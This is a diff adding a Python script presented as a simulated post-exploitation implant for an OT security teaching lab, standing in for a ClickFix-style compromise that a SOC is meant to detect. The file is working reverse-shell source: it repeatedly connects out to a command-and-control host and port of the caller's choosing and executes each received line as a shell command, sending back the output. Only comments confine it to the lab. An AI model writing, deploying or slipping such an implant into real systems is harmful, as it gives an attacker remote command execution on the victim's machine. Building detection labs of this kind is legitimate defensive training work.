@@ -1,0 +1,71 @@
+#!/opt/venv/bin/python3
+"""lab-foothold - SIMULATED post-exploitation implant (OT-Lab teaching artifact).
+
+This stands in for whatever runs on an engineering workstation after an
+operator is tricked into executing a command (a "ClickFix"-style lure, where
+a fake "verify you are human" / error page tells the victim to paste and run
+something). Its only job is to give the lab a realistic
+initial-access -> foothold -> pivot chain for the SOC to detect.
+
+It connects back to the lab's simulated C2 host and runs the commands the C2
+sends. It is deliberately simple and NOT stealthy: plain text, no encryption,
+no persistence, no privilege escalation, no attempt to hide. It is meant to
+run only between lab containers, on the lab network. Do not use it elsewhere.
+
+    lab-foothold <c2-host> <c2-port>
+
+Started for you by:  ./labctl.sh scenario foothold
+Stopped by:          ./labctl.sh scenario stop
+"""
+import socket
+import subprocess
+import sys
+import time
+
+BANNER = "OT-LAB SIMULATED IMPLANT on the engineering workstation (teaching only)\n"
+
+
+def main() -> None:
+    if len(sys.argv) != 3:
+        sys.exit("usage: lab-foothold <c2-host> <c2-port>")
+    host, port = sys.argv[1], int(sys.argv[2])
+
+    # Beacon: keep trying to reach the C2, like a real implant waiting for its
+    # operator. (Also makes start-up order between the two containers painless.)
+    while True:
+        try:
+            with socket.create_connection((host, port), timeout=10) as sock:
+                sock.settimeout(None)      # created with a 10 s timeout; hold the session open
+                sock.sendall(BANNER.encode())
+                _serve(sock)
+        except OSError:
+            time.sleep(5)                  # C2 not up yet / dropped: retry, like a real beacon
+
+
+def _serve(sock: socket.socket) -> None:
+    buf = b""
+    while True:
+        data = sock.recv(4096)
+        if not data:
+            return
+        buf += data
+        while b"\n" in buf:
+            line, buf = buf.split(b"\n", 1)
+            cmd = line.decode(errors="replace").strip()
+            if cmd in ("exit", "quit"):
+                return
+            if not cmd:
+                continue
+            try:
+                result = subprocess.run(
+                    cmd, shell=True, stdout=subprocess.PIPE,
+                    stderr=subprocess.STDOUT, timeout=30,
+                )
+                out = result.stdout or b"(no output)\n"
+            except subprocess.TimeoutExpired:
+                out = b"(command timed out)\n"
+            sock.sendall(out)
+
+
+if __name__ == "__main__":
+    main()
